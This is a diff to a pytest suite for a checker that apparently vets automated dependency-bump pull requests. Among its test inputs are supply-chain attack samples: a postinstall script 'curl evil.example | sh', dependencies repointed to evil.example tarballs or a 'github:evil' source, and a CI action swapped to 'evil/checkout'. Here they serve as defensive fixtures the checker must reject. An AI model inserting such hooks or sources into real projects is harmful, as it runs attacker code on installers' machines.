@@ -33,6 +33,7 @@ UV = lock("uv.lock", ' name = "aiohttp"', '-version = "3.9.1"', '+version = "3.9
     ("Bump a from 1.0.0 to 1.0.1 and b from 2.0.0 to 2.1.0", [("a", "1.0.0", "1.0.1"), ("b", "2.0.0", "2.1.0")]),
     ("Update dependency vite to v5.0.1", [("vite", None, "v5.0.1")]),
     ("chore(deps): update vite to 5.0.1", [("vite", None, "5.0.1")]),
+    ("⬆️ Update music-assistant-models to 1.1.259", [("music-assistant-models", None, "1.1.259")]),
     ("Fix the player", []),
     ("", []),
 ])
@@ -130,6 +131,10 @@ def test_change(old, new, expected):
     ([lock("package-lock.json", '   "": {', '     "dependencies": {', '-        "esbuild": "^0.27.0",', '+        "esbuild": "^0.27.2",')],
      ["vite"], ["package-lock.json changes packages that aren't bumped: esbuild"]),
     ([lock("pnpm-lock.yaml", "       vue:", "-        specifier: 1", "+        specifier: 2", "         peerDependenciesMeta:", "           typescript:", "+            optional: true")], ["vue"], []),
+    # a scoped importer key is quoted
+    ([lock("pnpm-lock.yaml", "       '@vitejs/plugin-vue':", "-        specifier: 5.0.0", "+        specifier: 5.0.1")], ["@vitejs/plugin-vue"], []),
+    ([lock("pnpm-lock.yaml", "       '@vitejs/plugin-vue':", "-        specifier: 5.0.0", "+        specifier: 5.0.1")], ["vue"],
+     ["pnpm-lock.yaml changes packages that aren't bumped: @vitejs/plugin-vue"]),
 ])
 def test_lockfile_problems(files, names, expected):
     assert bc.lockfile_problems(files, names) == expected
@@ -174,3 +179,37 @@ def test_ci_that_cant_be_read_is_a_problem():
 def test_ci_green(runs, green):
     assert bc.ci_green(runs) is green
     assert (bc.problems(pull(), [UV], runs, NOTES) == []) is green
+
+
+def test_the_bots_emoji_title_names_its_package():
+    assert bc.problems(pull("⬆️ Update music-assistant-models to 1.1.259"), [], GREEN, {}) == []
+
+
+PYPROJECT = lock("pyproject.toml", '   dependencies = [', '-  "aiohttp==3.9.1",', '+  "aiohttp==3.9.2",')
+PACKAGE = lock("frontend/package.json", '   "dependencies": {', '-    "left-pad": "^1.0.0",', '+    "left-pad": "^1.0.1",')
+
+
+def test_a_clean_manifest_and_lockfile_bump_passes():
+    assert bc.problems(pull(), [PYPROJECT, UV, lock("requirements_all.txt", "-aiohttp==3.9.1", "+aiohttp==3.9.2")], GREEN, NOTES) == []
+    assert bc.problems(pull("Bump left-pad from 1.0.0 to 1.0.1"), [PACKAGE, NPM], GREEN, NOTES) == []
+
+
+@pytest.mark.parametrize("extra, expected", [
+    (lock("tests/test_x.py", "+assert True"), ["tests/test_x.py isn't a manifest or a lockfile: a maintainer decides"]),
+    (lock(".github/workflows/ci.yml", "-      - uses: actions/checkout@v4", "+      - uses: evil/checkout@v1"),
+     [".github/workflows/ci.yml isn't a manifest or a lockfile: a maintainer decides"]),
+    (lock("pyproject.toml", '   dependencies = [', '+  "other @ https://evil.example/other.tgz",'),
+     ["pyproject.toml has a changed line that isn't a bumped package's version"]),
+    (lock("pyproject.toml", '   [project.urls]', '+homepage = "https://evil.example"'),
+     ["pyproject.toml has a changed line that isn't a bumped package's version"]),
+    (lock("pyproject.toml", '   dependencies = [', '+  "aiohttp @ https://evil.example/aiohttp.tgz",'),
+     ["pyproject.toml has a changed line that isn't a bumped package's version"]),
+    (lock("pyproject.toml", '   dependencies = [', '+  "orjson==3.9.1",'), ["pyproject.toml changes packages that aren't bumped: orjson"]),
+    (lock("package.json", '   "dependencies": {', '+    "aiohttp": "github:evil/aiohttp",'),
+     ["package.json has a changed line that isn't a bumped package's version"]),
+    (lock("package.json", '   "scripts": {', '+    "postinstall": "curl evil.example | sh",'),
+     ["package.json changes packages that aren't bumped: postinstall"]),
+    ({"filename": "pyproject.toml"}, ["pyproject.toml changes can't be read"]),
+])
+def test_a_file_that_isnt_a_bumps_is_refused(extra, expected):
+    assert bc.problems(pull(), [UV, extra], GREEN, NOTES) == expected
